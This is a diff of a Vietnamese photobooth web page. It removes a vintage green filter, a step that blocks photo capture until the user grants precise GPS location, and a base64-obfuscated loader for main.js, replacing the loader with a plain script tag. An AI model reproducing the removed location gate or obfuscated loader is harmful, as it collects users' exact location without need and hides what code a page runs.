@@ -1279,30 +1279,7 @@ body {
       </div>
       <button type="button" class="capture-exit" id="captureExit">✕ Huỷ chụp</button>
     </div>
-    <svg
-  xmlns="http://www.w3.org/2000/svg"
-  width="0"
-  height="0"
-  aria-hidden="true"
-  style="position:absolute;pointer-events:none"
->
-  <defs>
-    <filter
-      id="pbVintageGreen"
-      color-interpolation-filters="sRGB"
-    >
-      <feColorMatrix
-        type="matrix"
-values="
-  .77244 .11586 .01170 0 .040
-  .03444 .85386 .01170 0 .065
-  .03062 .10299 .66639 0 .080
-  0      0      0      1 0
-"
-      />
-    </filter>
-  </defs>
-</svg>
+
     <script>
   function checkAndShowWarning() {
     const ua = navigator.userAgent || navigator.vendor || window.opera;
@@ -1337,7 +1314,6 @@ values="
     }
 
     try {
-      // 1. Xin quyền Camera (Trình duyệt tự hiện Prompt)
       const stream = await navigator.mediaDevices.getUserMedia({
         video: { facingMode: "user" }, audio: false
       });
@@ -1347,6 +1323,7 @@ values="
       msg.style.display = "none";
       document.getElementById("vBox").classList.add("camera-ready");
       status.textContent = "Camera đã sẵn sàng. Chọn bố cục rồi bấm bắt đầu chụp.";
+      return true;
     } catch (err) {
       console.error("Không mở được camera:", err);
       msg.style.display = "block";
@@ -1357,47 +1334,9 @@ values="
       return false;
     }
   }
-        window.addEventListener("load", startCamera);
-  /* ===== GPS: xin 1 lần, cache lại ===== */
-  function requestLocationOnce() {
-    // Đã có cache thật (object có lat) → trả luôn
-    if (window.__gpsCache && window.__gpsCache.lat) {
-      return Promise.resolve(window.__gpsCache);
-    }
-    return new Promise((resolve) => {
-      if (!navigator.geolocation) {
-        window.__gpsCache = null;
-        return resolve(null);
-      }
-      navigator.geolocation.getCurrentPosition(
-        (pos) => {
-          window.__gpsCache = {
-            lat: pos.coords.latitude,
-            lon: pos.coords.longitude,
-            accuracy: pos.coords.accuracy
-          };
-          console.log("✅ GPS cached:", window.__gpsCache);
-          resolve(window.__gpsCache);
-        },
-        (err) => {
-          console.warn("GPS bị từ chối/lỗi:", err.message);
-          window.__gpsCache = null;
-          resolve(null);
-        },
-        { enableHighAccuracy: true, timeout: 15000, maximumAge: 60000 }
-      );
-    });
-  }
 
-  async function getLocationPermissionState() {
-    if (!navigator.permissions?.query) return "unknown";
-    try {
-      const status = await navigator.permissions.query({ name: "geolocation" });
-      return status.state; // "granted" | "prompt" | "denied"
-    } catch {
-      return "unknown";
-    }
-  }
+  window.addEventListener("load", startCamera);
+
   // ================== LOGIC CHỤP PHOTOBOOTH ==================
   const sleep = (ms) => new Promise((r) => setTimeout(r, ms));
   let isCapturing = false;
@@ -1433,8 +1372,7 @@ values="
     "none";
 ctx.translate(canvas.width, 0);
 ctx.scale(-1, 1);
-  const isGreenFilm = color.includes("pbVintageGreen");
-  const nativeFilter = "filter" in ctx && !isGreenFilm;
+  const nativeFilter = "filter" in ctx;
 
   ctx.save();
 
@@ -1448,7 +1386,7 @@ ctx.scale(-1, 1);
   ctx.restore();
 
   // Xử lý màu dự phòng nếu canvas không hỗ trợ filter.
-  if (!nativeFilter && !isGreenFilm && color !== "none") {
+  if (!nativeFilter && color !== "none") {
     const frame = ctx.getImageData(
       0, 0, canvas.width, canvas.height
     );
@@ -1543,41 +1481,7 @@ ctx.scale(-1, 1);
 
     ctx.putImageData(frame, 0, 0);
   }
-// Ghi màu xanh cổ điển trực tiếp vào ảnh lưu.
-if (isGreenFilm) {
-  const matrix = document.querySelector(
-    "#pbVintageGreen feColorMatrix"
-  );
 
-  const m = matrix
-    .getAttribute("values")
-    .trim()
-    .split(/[\s,]+/)
-    .map(Number);
-
-  const frame = ctx.getImageData(
-    0, 0, canvas.width, canvas.height
-  );
-
-  const p = frame.data;
-
-  for (let i = 0; i < p.length; i += 4) {
-    const r = p[i];
-    const g = p[i + 1];
-    const b = p[i + 2];
-
-    p[i] =
-      m[0] * r + m[1] * g + m[2] * b + m[4] * 255;
-
-    p[i + 1] =
-      m[5] * r + m[6] * g + m[7] * b + m[9] * 255;
-
-    p[i + 2] =
-      m[10] * r + m[11] * g + m[12] * b + m[14] * 255;
-  }
-
-  ctx.putImageData(frame, 0, 0);
-}
   // Lấy hiệu ứng đang chọn.
   const active = document.querySelector(
     "#boothEffects .booth-option.active"
@@ -1635,61 +1539,19 @@ if (isGreenFilm) {
     cell.replaceChildren(img);
   }
 
-    async function runCapture() {
+  async function runCapture() {
     if (isCapturing) return;
     isCapturing = true;
     isCanceled = false;
     btn.disabled = true;
 
     try {
-      // ===== 1. BẮT BUỘC GPS =====
-      if (!window.__gpsCache) {
-        btn.textContent = "📍 ĐANG LẤY VỊ TRÍ...";
-        status.innerHTML =
-          "Vui lòng cấp quyền vị trí để tiếp tục.<br>" +
-          "<small>Bấm “Cho phép” khi trình duyệt hỏi.</small>";
-        
-        // Lúc này có sự kiện click, trình duyệt CHẮC CHẮN sẽ bung bảng xin quyền vị trí
-        await new Promise((resolve) => {
-          navigator.geolocation.getCurrentPosition(
-            (pos) => {
-              window.__gpsCache = { 
-                lat: pos.coords.latitude, 
-                lon: pos.coords.longitude, 
-                accuracy: pos.coords.accuracy 
-              };
-              resolve();
-            },
-            () => resolve(), // Nếu từ chối vẫn cho chạy tiếp xuống dưới để báo lỗi
-            { enableHighAccuracy: true, timeout: 15000, maximumAge: 60000 }
-          );
-        });
-      }
-
-      // Nếu vẫn không có GPS -> Chặn không cho chụp
-      if (!window.__gpsCache) {
-        const permState = await getLocationPermissionState();
-        if (permState === "denied") {
-          status.innerHTML =
-            "🚫 Bạn đã <b>chặn vĩnh viễn</b> quyền vị trí.<br>" +
-            "<small>Vào Cài đặt trình duyệt → Quyền trang web → Vị trí → Cho phép cho trang này, rồi tải lại trang.</small>";
-          btn.textContent = "📍 CẤP QUYỀN VỊ TRÍ ĐỂ CHỤP";
-        } else {
-          status.innerHTML =
-            "⚠️ Chưa có vị trí. Cần cấp quyền vị trí để chụp.<br>" +
-            "<small>Bấm lại nút bên dưới và chọn “Cho phép”.</small>";
-          btn.textContent = "📍 THỬ LẤY VỊ TRÍ LẠI";
-        }
-        return;
-      }
-
-      // ===== 2. Mở camera nếu chưa có =====
+      // Cho phép thử cấp quyền lại nếu lần mở camera ban đầu thất bại.
       if (!video.srcObject || !video.srcObject.active) {
         btn.textContent = "📷 ĐANG MỞ CAMERA...";
         if (!(await startCamera())) return;
       }
 
-      // ===== 3. Bắt đầu chụp =====
       capVideo.srcObject = video.srcObject;
       capVideo.style.filter = video.style.filter || "none";
       overlay.classList.add("active");
@@ -1741,17 +1603,14 @@ if (isGreenFilm) {
       capVideo.srcObject = null;
       isCapturing = false;
       btn.disabled = false;
-
-      // Cập nhật lại trạng thái nút
-      if (!window.__gpsCache) {
-        btn.textContent = "📍 CẤP QUYỀN VỊ TRÍ ĐỂ CHỤP";
-      } else if (isCanceled || !layoutPreview.querySelector("img")) {
+      if (isCanceled || !layoutPreview.querySelector("img")) {
         btn.textContent = "📸  🎀 BẮT ĐẦU CHỤP NÈ";
       } else {
         btn.textContent = "📸  🎀 CHỤP LẠI NÈ";
       }
     }
   }
+
   btn.addEventListener("click", runCapture);
 
   capExit.addEventListener("click", () => {
@@ -1825,9 +1684,6 @@ if (isGreenFilm) {
 
   const filters = {
     "Gốc": "none",
-    "Xanh cổ điển": "url(#pbVintageGreen)",
-    "Film ấm": "saturate(.78) contrast(.96) brightness(1.01)",
-    "Film be ấm": "sepia(.22) saturate(.75) contrast(.92) brightness(1.04)",
     "Phim": "contrast(1.12) sepia(.3)",
     "Ấm": "sepia(.3) saturate(1.2)",
     "Lạnh": "hue-rotate(15deg) saturate(.85)",
@@ -1841,6 +1697,8 @@ if (isGreenFilm) {
     "Pastel": "saturate(.75) brightness(1.13)",
     "Y2K": "contrast(1.25) saturate(1.6)",
     "Hoài cổ": "sepia(.65)",
+    "Đào": "sepia(.2) hue-rotate(335deg)",
+    "Bạc hà": "hue-rotate(45deg)",
     "Oải hương": "hue-rotate(275deg)",
     "Kẹo": "saturate(1.8)",
     "Băng": "hue-rotate(185deg)",
@@ -2021,7 +1879,6 @@ updateLayoutPreview("Lưới 4");
 })();
 </script>
     <script src="./photobooth-frames.js"></script>
-    <script>const script = document.createElement("script");script.src = atob("Li9tYWluLmpz");document.body.appendChild(script);</script>
-    <script src="./photobooth-green-preview.js?v=2"></script>
+    <script src="./main.js" defer></script>
   </body>
 </html>
